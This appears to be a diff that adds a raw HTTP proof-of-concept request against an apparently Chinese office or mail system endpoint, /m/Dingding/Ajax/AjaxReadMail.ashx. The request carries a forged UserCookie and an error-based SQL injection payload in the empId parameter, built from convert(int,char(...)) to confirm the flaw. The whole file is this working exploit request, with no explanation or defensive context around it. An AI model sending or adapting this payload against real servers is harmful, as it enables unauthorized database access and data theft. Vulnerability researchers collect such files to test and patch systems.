@@ -1,0 +1,7 @@
+POST /m/Dingding/Ajax/AjaxReadMail.ashx HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 86
+Cookie: UserCookie={"empId":"1","corpId": "1"}
+
+method=GetEmpPic&empId='-1/convert(int,char(126)%2bchar(78)%2bchar(106)%2bchar(126))--
